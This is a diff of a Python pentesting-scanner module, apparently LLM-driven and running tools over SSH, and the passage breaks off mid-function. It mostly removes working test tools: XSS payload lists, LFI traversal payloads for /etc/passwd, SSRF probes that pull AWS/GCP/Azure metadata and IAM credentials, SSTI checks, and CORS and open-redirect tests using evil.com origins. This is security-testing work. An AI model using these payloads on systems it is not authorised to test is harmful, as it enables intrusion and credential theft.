@@ -2,6 +2,42 @@
 from agenticscanner.agents._agp_common import *  # noqa: F401,F403  (shared preamble)
 
 
+_ANTI_CSRF_PARAM_MARKERS = (
+    "csrf", "xsrf", "_token", "user_token", "authenticity_token", "csrfmiddlewaretoken",
+    "__requestverificationtoken", "antiforgery", "nonce", "__viewstate",
+    "__eventvalidation", "verification", "captcha", "recaptcha",
+)
+
+def _param_is_anti_csrf(name: str) -> bool:
+    n = (name or "").lower()
+    return bool(n) and any(mk in n for mk in _ANTI_CSRF_PARAM_MARKERS)
+
+def _normalize_url(u: str) -> str:
+    """Collapse '/./', trailing '/.', and duplicate slashes that relative-link
+    resolution leaves behind (e.g. ``/vulnerabilities/fi/.?page=include.php``).
+    Those bogus endpoints wasted a whole live scan: the LLM hammered the malformed
+    URL 59× and dedup missed the variants. Normalising at every KB write keeps one
+    clean endpoint so dedup works and tools hit the real path."""
+    if not u or "://" not in u:
+        # still collapse a bare path
+        pass
+    try:
+        m = re.match(r'^([a-zA-Z][\w+.\-]*://[^/]+)(.*)$', u)
+        head, rest = (m.group(1), m.group(2)) if m else ("", u)
+        if "?" in rest:
+            path, q = rest.split("?", 1)
+            q = "?" + q
+        else:
+            path, q = rest, ""
+        while "/./" in path:
+            path = path.replace("/./", "/")
+        while path.endswith("/."):
+            path = path[:-1]
+        path = re.sub(r'/{2,}', '/', path)
+        return head + path + q
+    except Exception:
+        return u
+
 class ToolExecutor:
     """Executes pentesting tools on remote Kali VM via SSH."""
 
@@ -249,6 +285,10 @@ class ToolExecutor:
         for k, v in self._auth_headers.items():
             flags += f" -H '{k}: {v}'"
         return flags
+
+    def _get_sqlmap_auth_flags(self) -> str:
+        """Canonical name used by callers/tests; delegates to _sqlmap_auth_flags."""
+        return self._sqlmap_auth_flags()
 
     def _sqlmap_auth_flags(self) -> str:
         """--cookie / -H flags carrying the captured session so sqlmap tests the AUTHENTICATED app.
@@ -1076,132 +1116,6 @@ class ToolExecutor:
                           f"paste it. (preview: {token[:40]}…)")
         return False, f"[captcha] failed to solve {ctype} (check CAPTCHA_API_KEY balance/validity)."
 
-    def _tool_web_audit(self, args: dict) -> tuple[bool, str]:
-        """#14: native Burp-class deterministic web scan — crawl → passive audit → active audit
-        (SQLi error/boolean/time, XSS, LFI, SSTI, cmdi, + OAST). One call finds & CONFIRMS the
-        findable vulns with real evidence, so the AI never has to hand-craft payloads. Findings
-        flow into the KB via _auto_detect_findings (the [WEBAUDIT_JSON] block below)."""
-        import os as _os
-        try:
-            from agenticscanner.scanners.web_audit import run_web_audit_sync
-        except Exception as e:
-            return False, f"ERROR: web_audit module unavailable: {e}"
-        url = self._validate_url(args.get("url", ""))
-        if not url:
-            return False, "ERROR: invalid URL"
-        max_pages = min(60, max(1, int(args.get("max_pages", 25))))
-        time_checks = str(args.get("time_checks", "true")).lower() not in ("false", "0", "no")
-        # OAST: bridge the engine's OOB canary server to web_audit's Collaborator-style hook
-        # so blind SSRF/cmdi/SQLi are caught out-of-band. Only when the OOB server is live.
-        oob_adapter = None
-        _oob = getattr(self, "_oob", None)
-        if _oob is not None and getattr(_oob, "is_active", False) and getattr(_oob, "mode", "") == "interactsh":
-            class _OASTAdapter:
-                def __init__(self, o, tgt):
-                    self.o, self.tgt = o, tgt
-
-                def new_payload(self):
-                    d = self.o.generate_payload("ssrf", self.tgt, "") or {}
-                    cb = d.get("http_callback") or (d.get("payloads") or [""])[0]
-                    cid = d.get("canary_id") or ""
-                    if not cid and cb:
-                        cid = cb.split("//", 1)[-1].split("/")[0].split(".")[0]
-                    return cid, cb
-
-                def check(self, token):
-                    try:
-                        return bool(self.o.has_interaction(token, wait_seconds=0))
-                    except Exception:
-                        return False
-            oob_adapter = _OASTAdapter(_oob, url)
-        # Forward the authenticated session (from a prior `login` / `set_auth` / solved captcha) so
-        # web_audit crawls + audits the POST-LOGIN attack surface, not only public pages.
-        _wa_headers = dict(self._auth_headers or {})
-        if self._auth_cookies:
-            _wa_headers["Cookie"] = "; ".join(f"{k}={v}" for k, v in self._auth_cookies.items())
-        # Optional inline login-macro: web_audit logs in itself before crawling.
-        _login = None
-        if args.get("login_url") or args.get("username"):
-            _login = {"url": self._validate_url(args.get("login_url", "")) or url,
-                      "username": args.get("username", ""), "password": args.get("password", ""),
-                      "user_field": args.get("user_field", "username"),
-                      "pass_field": args.get("pass_field", "password")}
-        # RENDER-CRAWL WIRING: forward endpoints the headless browser discovered (self._discovered_
-        # requests, populated by browser_scan/browser_crawl) + any caller-supplied ones, so the active
-        # auditor tests the JS-only attack surface too. `crawl=false` audits only seed+extras (fast
-        # targeted follow-up pass after the render-crawl) instead of re-crawling the whole site.
-        _extra = list(getattr(self, "_discovered_requests", []) or [])
-        _arg_extra = args.get("extra_requests")
-        if isinstance(_arg_extra, list):
-            _extra += _arg_extra
-        _crawl = str(args.get("crawl", "true")).lower() not in ("false", "0", "no")
-        if _extra:
-            print(f"    [web_audit] forwarding {len(_extra)} render-crawl/API endpoint(s) as active "
-                  f"insertion points (crawl={_crawl})")
-        data = run_web_audit_sync(url, max_pages=max_pages, time_checks=time_checks,
-                                  oob=oob_adapter, proxy=_os.getenv("WEB_AUDIT_PROXY", ""),
-                                  headers=_wa_headers or None, login=_login,
-                                  extra_requests=(_extra or None), crawl=_crawl)
-        if data.get("error"):
-            return False, f"[web_audit] error: {data['error']}"
-        fs = data.get("findings", [])
-        # Remember web_audit's CONFIRMED SQLi params so a later sqlmap call can be FED the proven
-        # param + technique. sqlmap at default level/risk often says "not injectable" on a param we
-        # already VERIFIED (e.g. showforum.asp?id in the testasp run); feeding it -p/--technique and a
-        # higher level fixes that. Keyed by (netloc, path).
-        try:
-            import urllib.parse as _upx
-            _store = getattr(self, "_confirmed_sqli", None)
-            if _store is None:
-                _store = self._confirmed_sqli = {}
-            for _f in fs:
-                if _f.get("category") == "sqli" and _f.get("verified") and _f.get("param"):
-                    _pu = _upx.urlsplit(_f.get("url") or url)
-                    # Keep EVERY confirmed param on a path ({name: technique}), not just the last —
-                    # /api/config has 4 (awsBucket, sql, googlemaps, config). Storing only one made
-                    # the sqlmap hint feed a param absent from the URL, so sqlmap skipped the target.
-                    _store.setdefault((_pu.netloc, _pu.path), {})[_f.get("param")] = _f.get("technique", "")
-        except Exception:
-            pass
-        # Capture ALL confirmed exploitable (endpoint, param, payload-context) so the deterministic
-        # LFI/cmdi/SSTI drivers can DEEPEN them (multi-file read / `id`) without the LLM. Mirrors
-        # _confirmed_sqli but for the code/file-read classes.
-        try:
-            _exp = getattr(self, "_confirmed_exploitable", None)
-            if _exp is None:
-                _exp = self._confirmed_exploitable = []
-            _seen_exp = {(x["category"], x["url"], x["param"]) for x in _exp}
-            for _f in fs:
-                _c = (_f.get("category") or "").lower()
-                if (_f.get("verified") and _f.get("param") and _c in (
-                        "lfi", "path_traversal", "file_read", "ssti", "rce",
-                        "cmdi", "command_injection", "code_injection", "ssrf")):
-                    _rec = {"category": _c, "url": _f.get("url") or url, "param": _f.get("param"),
-                            "technique": _f.get("technique", ""), "evidence": _f.get("evidence", "")}
-                    if (_rec["category"], _rec["url"], _rec["param"]) not in _seen_exp:
-                        _exp.append(_rec)
-                        _seen_exp.add((_rec["category"], _rec["url"], _rec["param"]))
-        except Exception:
-            pass
-        hi = [f for f in fs if f.get("severity") in ("critical", "high")]
-        lines = [f"[web_audit] crawled {data.get('pages',0)} pages, tested "
-                 f"{data.get('insertion_points',0)} insertion points -> {len(fs)} findings "
-                 f"({len(hi)} high/critical)."]
-        for f in fs[:25]:
-            lines.append(f"  [{f['severity']}] {f['category']}/{f['technique']} "
-                         f"param={f.get('param') or '-'} {'[VERIFIED]' if f.get('verified') else ''} "
-                         f"{f.get('url','')} :: {f.get('evidence','')[:120]}")
-        # Surface every crawled URL so _extract_knowledge's Full-URLs regex seeds kb.urls_discovered.
-        # These include robots.txt/sitemap hidden paths (e.g. a CTF stage dir) that carry no finding
-        # of their own — without this the engine never learns they exist (multi-stage progression).
-        disc = data.get("discovered", [])
-        if disc:
-            lines.append(f"[web_audit] discovered {len(disc)} crawled URLs "
-                         f"(incl. robots/sitemap hidden paths):")
-            for u in disc[:60]:
-                lines.append(f"  {u}")
-        lines.append("[WEBAUDIT_JSON]" + json.dumps(fs) + "[/WEBAUDIT_JSON]")
-        return (len(hi) > 0), "\n".join(lines)
 
     # -- Exploit --
     def _curl_sqli_probe(self, url: str) -> tuple[str, str]:
@@ -1467,104 +1381,6 @@ class ToolExecutor:
             return "attribute"
         return "html-text"
 
-    def _tool_xss_test(self, args: dict) -> tuple[bool, str]:
-        url = self._validate_url(args.get("url", ""))
-        if not url:
-            return False, "ERROR: Invalid URL"
-        param = args.get("param", "")
-        user_payload = args.get("payload", "")
-        import urllib.parse
-        # Comprehensive XSS payload list for bug bounty
-        payloads = [
-            '<script>alert(1)</script>',
-            '"><script>alert(1)</script>',
-            "'-alert(1)-'",
-            '<img src=x onerror=alert(1)>',
-            '"><img src=x onerror=alert(1)>',
-            '<svg onload=alert(1)>',
-            '"><svg/onload=alert(1)>',
-            "javascript:alert(1)//",
-            '<details open ontoggle=alert(1)>',
-            '{{7*7}}',  # Template injection check
-            '${7*7}',   # Template literal
-            '<img src=x onerror=prompt(1)>',
-            '"onmouseover="alert(1)',
-            "';alert(String.fromCharCode(88,83,83))//",
-        ]
-        if user_payload and user_payload not in payloads:
-            payloads.insert(0, user_payload)
-        # WAF evasion: expand payloads with encoding/obfuscation variants
-        payloads = self._waf_transform_payloads(payloads, "xss")
-        _auth = self._get_cookie_flag() + self._get_auth_header_flags()   # authenticated XSS test
-        confirmed = []
-        hit_body = ""
-        for payload in payloads[:10]:  # Test up to 10 payloads
-            encoded = urllib.parse.quote(payload)
-            test_url = f"{url}?{param}={encoded}" if '?' not in url else f"{url}&{param}={encoded}"
-            out, err, code = self._ssh(f"curl -s -i{_auth} {self._sanitize_shell_arg(test_url)}", timeout=15)
-            resp = out or ""
-            # Split headers and body, check Content-Type
-            parts = resp.split("\r\n\r\n", 1)
-            headers = parts[0].lower() if parts else ""
-            body = parts[1] if len(parts) > 1 else resp
-            is_html = "text/html" in headers or "application/xhtml" in headers or "content-type" not in headers
-            # Check payload is reflected UNENCODED in HTML body
-            html_encoded = payload.replace("<", "&lt;").replace(">", "&gt;")
-            if payload in body and is_html and html_encoded not in body:
-                confirmed.append(payload)
-                hit_body = body
-                if len(confirmed) >= 3:
-                    break  # Found enough
-            elif payload in body and is_html:
-                # Payload appears but might be encoded — weaker signal
-                pass
-        # Also test POST if it's a form endpoint
-        if not confirmed:
-            for payload in payloads[:5]:
-                data = f"{param}={urllib.parse.quote(payload)}"
-                out, err, code = self._ssh(f"curl -s -i -X POST{_auth} -d {self._sanitize_shell_arg(data)} {self._sanitize_shell_arg(url)}", timeout=15)
-                body = out or ""
-                if payload in body:
-                    confirmed.append(f"POST:{payload}")
-                    hit_body = body
-                    break
-        if confirmed:
-            first = confirmed[0].replace("POST:", "")
-            ctx = self._xss_context(hit_body, first)
-            executable = (ctx in ("html-text", "javascript")
-                          or any(h in first for h in ("onerror", "onload", "ontoggle", "onmouseover")))
-            result = f"[!!!] XSS reflected UNENCODED - {len(confirmed)} payload(s); context={ctx}\n"
-            for p in confirmed:
-                result += f"  Payload: {p}\n"
-            result += f"\nURL: {url}?{param}=PAYLOAD\n"
-            # Escalate to dalfox for a thorough, context-aware second opinion / real PoC.
-            try:
-                probe_url = url + (("&" if "?" in url else "?") + f"{param}=1")
-                dfx, _e, _c = self._ssh(
-                    f"dalfox url {self._sanitize_shell_arg(probe_url)} --silence --no-color 2>/dev/null | head -c 3000",
-                    timeout=90)
-                low = (dfx or "").lower()
-                if dfx and ("[poc]" in low or "[v]" in low or "triggered" in low):
-                    result += f"\n[dalfox CONFIRMED — real PoC]\n{dfx}"
-                elif dfx and dfx.strip() and "not installed" not in low:
-                    result += f"\n[dalfox]\n{dfx[:800]}"
-            except Exception:
-                pass
-            if executable:
-                result += ("\n[VERIFY] reflection is in an executing context — confirm real DOM "
-                           "execution with browser_xss on the same url+param.")
-            return True, self._truncate(result)
-        # SSTI detection using unique math expressions (avoid 7*7=49 false positives)
-        ssti_tests = [("{{1337*7331}}", "9801547"), ("${1337*7331}", "9801547")]
-        for payload, expected in ssti_tests:
-            encoded = urllib.parse.quote(payload)
-            test_url = f"{url}?{param}={encoded}" if '?' not in url else f"{url}&{param}={encoded}"
-            out, err, code = self._ssh(f"curl -s{self._get_cookie_flag()}{self._get_auth_header_flags()} {self._sanitize_shell_arg(test_url)}", timeout=10)
-            body = out or ""
-            expr_clean = payload.replace("{","").replace("$","").replace("}","")
-            if expected in body and expr_clean not in body:
-                return True, self._truncate(f"[!!!] SSTI DETECTED via XSS test! {payload}={expected}\nURL: {test_url}")
-        return True, self._truncate(f"[*] XSS not confirmed after {len(payloads)} payloads.\nURL: {url}?{param}=")
 
     def _tool_dalfox_xss(self, args: dict) -> tuple[bool, str]:
         url = self._validate_url(args.get("url", ""))
@@ -1575,205 +1391,8 @@ class ToolExecutor:
             timeout=120)
         return True, self._truncate(out or err)
 
-    def _tool_lfi_test(self, args: dict) -> tuple[bool, str]:
-        url = self._validate_url(args.get("url", ""))
-        if not url:
-            return False, "ERROR: Invalid URL"
-        param = args.get("param", "")
-        payload = args.get("payload", "../../../../etc/passwd")
-        import urllib.parse
-        # Try multiple LFI payloads for thorough testing
-        payloads = [
-            payload,
-            "....//....//....//....//etc/passwd",  # Filter bypass
-            "..%2f..%2f..%2f..%2fetc%2fpasswd",   # URL encoded
-            "..%252f..%252f..%252fetc%252fpasswd", # Double URL encoded
-            "/etc/passwd%00",                       # Null byte
-            "php://filter/convert.base64-encode/resource=/etc/passwd",  # PHP wrapper
-            "file:///etc/passwd",                   # File protocol
-        ]
-        # WAF evasion: expand payloads with encoding/obfuscation variants
-        payloads = self._waf_transform_payloads(payloads, "lfi")
-        lfi_strong = ["root:x:0:0:", "root:x:0:0:root"]  # Strong indicators only
-        lfi_medium = ["/bin/bash", "/bin/sh", "daemon:x:", "www-data:x:"]
-        sql_error_indicators = ["sql syntax", "mysql", "syntax error", "ORA-", "PostgreSQL"]
-        for p in payloads:
-            encoded = urllib.parse.quote(p)
-            test_url = f"{url}?{param}={encoded}" if '?' not in url else f"{url}&{param}={encoded}"
-            out, err, code = self._ssh(f"curl -s{self._get_cookie_flag()}{self._get_auth_header_flags()} {self._sanitize_shell_arg(test_url)}", timeout=20)
-            result = out or err
-            # Check for SQL errors (false positive - it's SQLi not LFI)
-            if any(ind.lower() in result.lower() for ind in sql_error_indicators):
-                continue  # Skip, this is a SQL error not LFI
-            # Strong confirmation: root:x:0:0: in response body
-            if any(ind in result for ind in lfi_strong):
-                return True, self._truncate(f"[!!!] LFI CONFIRMED - /etc/passwd READABLE!\nPayload: {p}\n\n{result}")
-            # Medium confirmation: needs at least 2 indicators
-            matches = sum(1 for ind in lfi_medium if ind in result)
-            if matches >= 2:
-                return True, self._truncate(f"[!!] LFI LIKELY - Multiple indicators found\nPayload: {p}\n\n{result}")
-        # Also test Windows paths
-        win_payloads = ["..\\..\\..\\..\\windows\\win.ini", "..\\..\\..\\..\\boot.ini"]
-        for p in win_payloads:
-            encoded = urllib.parse.quote(p)
-            test_url = f"{url}?{param}={encoded}" if '?' not in url else f"{url}&{param}={encoded}"
-            out, err, code = self._ssh(f"curl -s{self._get_cookie_flag()}{self._get_auth_header_flags()} {self._sanitize_shell_arg(test_url)}", timeout=15)
-            result = out or err
-            if "[extensions]" in result.lower() or "[boot loader]" in result.lower():
-                return True, self._truncate(f"[!!!] LFI CONFIRMED - Windows file readable!\nPayload: {p}\n\n{result}")
-        return True, self._truncate(f"[*] LFI not confirmed after {len(payloads)+len(win_payloads)} payloads.\nTarget: {url}?{param}=")
 
-    def _tool_ssrf_test(self, args: dict) -> tuple[bool, str]:
-        url = self._validate_url(args.get("url", ""))
-        if not url:
-            return False, "ERROR: Invalid URL"
-        param = args.get("param", "url")
-        import urllib.parse
-        
-        results = []
-        
-        # Strategy 1: OOB callback (most reliable)
-        if hasattr(self, '_oob_server') and self._oob_server and self._oob_server.is_active:
-            oob_data = self._oob_server.generate_payload("ssrf", url, param)
-            canary_id = oob_data.get("canary_id", "")
-            callback_url = oob_data.get("http_callback", "")
-            if callback_url:
-                encoded = urllib.parse.quote(callback_url)
-                test_url = f"{url}?{param}={encoded}" if '?' not in url else f"{url}&{param}={encoded}"
-                self._ssh(f"curl -s{self._get_cookie_flag()}{self._get_auth_header_flags()} {self._sanitize_shell_arg(test_url)}", timeout=15)
-                # Check for OOB interaction
-                import time as _t
-                _t.sleep(5)
-                if self._oob_server.has_interaction(canary_id, wait_seconds=5):
-                    return True, self._truncate(
-                        f"[!!!] SSRF CONFIRMED via OOB callback!\n"
-                        f"Target made external request to: {callback_url}\n"
-                        f"URL: {test_url}\n"
-                        f"Canary: {canary_id}"
-                    )
-                results.append(f"[*] OOB callback sent ({callback_url}) — no interaction yet")
-        
-        # Strategy 2: Cloud metadata endpoints (IMDSv1, IMDSv2, GCP, Azure)
-        # IMDSv1 (direct GET)
-        metadata_tests = [
-            ("http://169.254.169.254/latest/meta-data/", ["ami-id", "instance-id", "instance-type", "local-ipv4"], None),
-            ("http://169.254.169.254/latest/meta-data/iam/security-credentials/", ["AccessKeyId", "SecretAccessKey"], None),
-            # GCP requires Metadata-Flavor header
-            ("http://metadata.google.internal/computeMetadata/v1/?recursive=true", ["project-id", "zone", "instance"], "Metadata-Flavor: Google"),
-            # Azure IMDS
-            ("http://169.254.169.254/metadata/instance?api-version=2021-02-01", ["compute", "vmId", "location"], "Metadata: true"),
-        ]
-        for payload_url, indicators, extra_header in metadata_tests:
-            encoded = urllib.parse.quote(payload_url)
-            test_url = f"{url}?{param}={encoded}" if '?' not in url else f"{url}&{param}={encoded}"
-            header_flag = f"-H '{extra_header}'" if extra_header else ""
-            out, err, code = self._ssh(f"curl -s{self._get_cookie_flag()}{self._get_auth_header_flags()} {header_flag} {self._sanitize_shell_arg(test_url)}", timeout=15)
-            body = out or err or ""
-            matches = sum(1 for ind in indicators if ind.lower() in body.lower())
-            if matches >= 2:
-                return True, self._truncate(
-                    f"[!!!] SSRF CONFIRMED - Cloud metadata accessible!\n"
-                    f"Payload: {payload_url}\n"
-                    f"Matched indicators: {matches}/{len(indicators)}\n\n{body}"
-                )
 
-        # IMDSv2 token-based workflow (AWS enforces PUT for token)
-        # Step 1: Try to acquire token via SSRF
-        imdsv2_token_url = "http://169.254.169.254/latest/api/token"
-        encoded_token_url = urllib.parse.quote(imdsv2_token_url)
-        token_test = f"{url}?{param}={encoded_token_url}" if '?' not in url else f"{url}&{param}={encoded_token_url}"
-        # IMDSv2 needs PUT method with TTL header - test if app forwards PUT
-        out_t, _, _ = self._ssh(
-            f"curl -s -X PUT -H 'X-aws-ec2-metadata-token-ttl-seconds: 21600' "
-            f"{self._sanitize_shell_arg(token_test)}", timeout=15)
-        token = (out_t or "").strip()
-        if token and len(token) > 20 and "<!DOCTYPE" not in token.upper():
-            results.append(f"[!!!] IMDSv2 token obtained via SSRF: {token[:40]}...")
-            # Use token to fetch sensitive metadata
-            for meta_path in ["/latest/meta-data/iam/security-credentials/",
-                              "/latest/user-data",
-                              "/latest/meta-data/identity-credentials/ec2/security-credentials/ec2-instance"]:
-                meta_url = urllib.parse.quote(f"http://169.254.169.254{meta_path}")
-                meta_test = f"{url}?{param}={meta_url}" if '?' not in url else f"{url}&{param}={meta_url}"
-                out_m, _, _ = self._ssh(
-                    f"curl -s -H 'X-aws-ec2-metadata-token: {self._sanitize_shell_arg(token)}' "
-                    f"{self._sanitize_shell_arg(meta_test)}", timeout=15)
-                body_m = out_m or ""
-                if any(k in body_m for k in ["AccessKeyId", "SecretAccessKey", "Token"]):
-                    return True, self._truncate(
-                        f"[!!!] SSRF + IMDSv2 CONFIRMED - AWS credentials exfiltrated!\n"
-                        f"Token: {token[:40]}...\nPath: {meta_path}\n\n{body_m}"
-                    )
-        
-        # Strategy 3: Internal service probing
-        internal_payloads = [
-            ("http://127.0.0.1:22", ["ssh", "openssh"]),
-            ("http://127.0.0.1:3306", ["mysql", "mariadb"]),
-            ("http://[::1]/", ["<title>", "index of"]),
-        ]
-        for payload_url, indicators in internal_payloads:
-            encoded = urllib.parse.quote(payload_url)
-            test_url = f"{url}?{param}={encoded}" if '?' not in url else f"{url}&{param}={encoded}"
-            out, err, code = self._ssh(f"curl -s{self._get_cookie_flag()}{self._get_auth_header_flags()} {self._sanitize_shell_arg(test_url)}", timeout=15)
-            body = out or err or ""
-            # Compare with normal page to avoid false positive from target's own response
-            if any(ind.lower() in body.lower() for ind in indicators):
-                # Check if the response is different from the normal page response
-                normal_out, _, _ = self._ssh(f"curl -s{self._get_cookie_flag()}{self._get_auth_header_flags()} {self._sanitize_shell_arg(url)}", timeout=15)
-                normal_body = normal_out or ""
-                # If response is substantially different from normal page, it's a potential SSRF
-                if len(body) > 50 and body.strip() != normal_body.strip():
-                    results.append(f"[!] Internal service response via {payload_url} (different from normal page)")
-        
-        if results:
-            return True, self._truncate("\n".join(results) + f"\nURL: {url}?{param}=")
-        
-        # Legacy fallback for basic keyword detection
-        payload = args.get("payload", "http://127.0.0.1")
-        encoded = urllib.parse.quote(payload)
-        test_url = f"{url}?{param}={encoded}" if '?' not in url else f"{url}&{param}={encoded}"
-        out, err, code = self._ssh(f"curl -s -i {self._sanitize_shell_arg(test_url)}", timeout=30)
-        result = out or err
-        return True, self._truncate(f"[*] SSRF test completed — no strong indicators.\n\n{result}")
-
-    def _tool_ssti_test(self, args: dict) -> tuple[bool, str]:
-        url = self._validate_url(args.get("url", ""))
-        if not url:
-            return False, "ERROR: Invalid URL"
-        param = args.get("param", "name")
-        import urllib.parse
-        # Use unique math expressions that won't appear naturally in any page
-        ssti_tests = [
-            ("{{1337*7331}}", "9801547"),    # Jinja2/Twig
-            ("${1337*7331}", "9801547"),      # FreeMarker/Velocity
-            ("#{1337*7331}", "9801547"),      # Ruby ERB
-            ("{{9876*1234}}", "12187784"),    # Cross-verify with second expression
-        ]
-        confirmed = []
-        for expression, expected in ssti_tests:
-            encoded = urllib.parse.quote(expression)
-            test_url = f"{url}?{param}={encoded}" if '?' not in url else f"{url}&{param}={encoded}"
-            out, err, code = self._ssh(f"curl -s{self._get_cookie_flag()}{self._get_auth_header_flags()} {self._sanitize_shell_arg(test_url)}", timeout=15)
-            body = out or ""
-            # Strict check: expected result must appear AND original expression must NOT
-            expr_clean = expression.replace("{", "").replace("}", "").replace("$", "").replace("#", "")
-            if expected in body and expr_clean not in body:
-                confirmed.append(f"{expression} = {expected}")
-        
-        if len(confirmed) >= 2:
-            return True, self._truncate(f"[!!!] SSTI CONFIRMED with {len(confirmed)} expressions!\n" + "\n".join(f"  {c}" for c in confirmed) + f"\nURL: {url}?{param}=")
-        elif len(confirmed) == 1:
-            return True, self._truncate(f"[!!] SSTI LIKELY - {confirmed[0]}\nURL: {url}?{param}=\nNeeds manual verification.")
-        
-        # Fallback: check if any template syntax is evaluated
-        payload = args.get("payload", "{{7*7}}")
-        encoded = urllib.parse.quote(payload)
-        test_url = f"{url}?{param}={encoded}" if '?' not in url else f"{url}&{param}={encoded}"
-        out, err, code = self._ssh(f"curl -s{self._get_cookie_flag()}{self._get_auth_header_flags()} {self._sanitize_shell_arg(test_url)}", timeout=30)
-        result = out or err
-        if payload in result:
-            result = f"[*] Payload reflected but not evaluated.\n\n{result}"
-        return True, self._truncate(result)
 
     def _tool_commix_test(self, args: dict) -> tuple[bool, str]:
         url = self._validate_url(args.get("url", ""))
@@ -2201,68 +1820,8 @@ class ToolExecutor:
     # ═══════════════════════════════════════════════════════════════
 
     # -- C3: CSRF Testing --
-    def _tool_csrf_test(self, args: dict) -> tuple[bool, str]:
-        url = self._validate_url(args.get("url", ""))
-        if not url:
-            return False, "ERROR: Invalid URL"
-        # Check for CSRF protections
-        out, err, code = self._ssh(f"curl -s -i {self._sanitize_shell_arg(url)}", timeout=20)
-        resp = out or err
-        resp_lower = resp.lower()
-        issues = []
-        # Check for CSRF tokens in forms
-        has_csrf_token = any(t in resp_lower for t in [
-            'csrf', '_token', 'authenticity_token', 'csrfmiddlewaretoken',
-            '__requestverificationtoken', 'antiforgery'
-        ])
-        has_form = '<form' in resp_lower
-        # Check SameSite cookie attribute
-        has_samesite = 'samesite' in resp_lower
-        if has_form and not has_csrf_token:
-            issues.append("[!!!] CSRF VULNERABILITY - Form found WITHOUT CSRF token!")
-            issues.append(f"URL: {url}")
-            issues.append("Impact: Attacker can forge requests on behalf of authenticated users")
-        if 'set-cookie' in resp_lower and not has_samesite:
-            issues.append("[!!] Missing SameSite cookie attribute - CSRF risk increased")
-        # Check for state-changing methods without protection
-        if not issues:
-            # Try sending POST without any token
-            out2, err2, code2 = self._ssh(
-                f"curl -s -i -X POST -d 'test=1' -H 'Origin: https://evil.com' {self._sanitize_shell_arg(url)}", timeout=15)
-            resp2 = out2 or err2
-            if '200' in resp2[:50] or '302' in resp2[:50]:
-                issues.append("[!] POST request accepted without CSRF token (might be vulnerable)")
-        if issues:
-            return True, self._truncate("\n".join(issues))
-        return True, f"[*] CSRF protections appear to be in place for {url}"
 
 
-    def _tool_cors_test(self, args: dict) -> tuple[bool, str]:
-        url = self._validate_url(args.get("url", ""))
-        if not url:
-            return False, "ERROR: Invalid URL"
-        # Test multiple origins for CORS misconfiguration
-        origins = [
-            "https://evil.com",
-            "https://attacker.com",
-            "null",
-            f"https://{url.split('/')[2]}.evil.com" if '/' in url else "https://evil.com",
-        ]
-        results = []
-        for origin in origins:
-            out, err, code = self._ssh(
-                f"curl -s -i -H 'Origin: {origin}' {self._sanitize_shell_arg(url)}", timeout=15)
-            resp = out or err
-            resp_lower = resp.lower()
-            if "access-control-allow-origin" in resp_lower:
-                if origin.lower() in resp_lower or "*" in resp_lower:
-                    creds = "access-control-allow-credentials: true" in resp_lower
-                    results.append(f"[!!!] CORS MISCONFIGURATION!\nOrigin: {origin}\nReflected: YES\nCredentials: {creds}\n")
-                    if creds:
-                        results.append("CRITICAL: Credentials allowed with reflected origin!")
-        if results:
-            return True, self._truncate("\n".join(results))
-        return True, "[*] CORS properly configured - no misconfiguration found."
 
 
     def _tool_ssl_test(self, args: dict) -> tuple[bool, str]:
@@ -2293,150 +1852,10 @@ class ToolExecutor:
         return True, "\n".join(analysis) + f"\n\n{self._truncate(result)}"
 
     # -- C6: Open Redirect Testing --
-    def _tool_open_redirect_test(self, args: dict) -> tuple[bool, str]:
-        url = self._validate_url(args.get("url", ""))
-        if not url:
-            return False, "ERROR: Invalid URL"
-        param = args.get("param", "url")
-        import urllib.parse
-        # Multiple redirect payloads for bug bounty
-        payloads = [
-            "https://evil.com",
-            "//evil.com",
-            "/\\evil.com",
-            "https://evil.com%00",
-            "https://evil.com%23",
-            "////evil.com",
-            "https:///evil.com",
-            "//%2F/evil.com",
-        ]
-        for payload in payloads:
-            encoded = urllib.parse.quote(payload, safe='')
-            test_url = f"{url}?{param}={encoded}" if '?' not in url else f"{url}&{param}={encoded}"
-            out, err, code = self._ssh(
-                f"curl -s -i -L --max-redirs 0 {self._sanitize_shell_arg(test_url)}", timeout=15)
-            resp = (out or err).lower()
-            if "location:" in resp:
-                import re as _re
-                loc = _re.search(r"location:\s*(.+)", resp)
-                if loc and "evil.com" in loc.group(1).lower():
-                    return True, self._truncate(
-                        f"[!!!] OPEN REDIRECT CONFIRMED!\n"
-                        f"Payload: {payload}\n"
-                        f"Redirect to: {loc.group(1).strip()}\n"
-                        f"URL: {test_url}")
-        return True, f"[*] No open redirect found on {url} param={param}"
 
 
-    def _tool_idor_test(self, args: dict) -> tuple[bool, str]:
-        """Test for Insecure Direct Object Reference."""
-        url = self._validate_url(args.get("url", ""))
-        if not url:
-            return False, "ERROR: Invalid URL"
-        param = args.get("param", "id")
-        cookie = self._get_cookie_flag()
-        auth = self._get_auth_header_flags()
-        
-        # Test sequential IDs
-        results = []
-        responses = {}
-        for test_id in ["1", "2", "100", "999", "0", "-1"]:
-            test_url = f"{url}?{param}={test_id}" if "?" not in url else f"{url}&{param}={test_id}"
-            out, err, code = self._ssh(
-                f"curl -s -o /dev/null -w '%{{http_code}}:%{{size_download}}' {self._sanitize_shell_arg(test_url)}{cookie}{auth}",
-                timeout=15)
-            resp = out or err or ""
-            responses[test_id] = resp
-            results.append(f"  ID={test_id}: {resp}")
-        
-        # Analyze
-        unique_responses = set(responses.values())
-        if len(unique_responses) > 2:
-            results.insert(0, "[!] POTENTIAL IDOR - Different responses for different IDs!")
-        else:
-            results.insert(0, "[*] Responses appear uniform - IDOR less likely.")
-        
-        return True, "\n".join(results)
 
     # -- C1/H9: JWT Testing --
-    def _tool_jwt_test(self, args: dict) -> tuple[bool, str]:
-        """Test JWT token for common vulnerabilities."""
-        token = args.get("token", "")
-        url = self._validate_url(args.get("url", "")) if args.get("url") else ""
-        
-        if not token and url:
-            # Try to extract JWT from response
-            out, err, code = self._ssh(f"curl -s -I {self._sanitize_shell_arg(url)}", timeout=15)
-            resp = out or err or ""
-            import re as _re
-            jwt_match = _re.search(r'eyJ[A-Za-z0-9_-]+\.eyJ[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+', resp)
-            if jwt_match:
-                token = jwt_match.group(0)
-        
-        if not token:
-            return True, "[*] No JWT token found or provided."
-        
-        results = [f"[*] Testing JWT: {token[:50]}..."]
-        
-        # Decode header and payload (base64)
-        parts = token.split(".")
-        if len(parts) != 3:
-            return True, "[*] Invalid JWT format (not 3 parts)."
-        
-        import base64
-        try:
-            # Decode header
-            header_b64 = parts[0] + "=" * (4 - len(parts[0]) % 4)
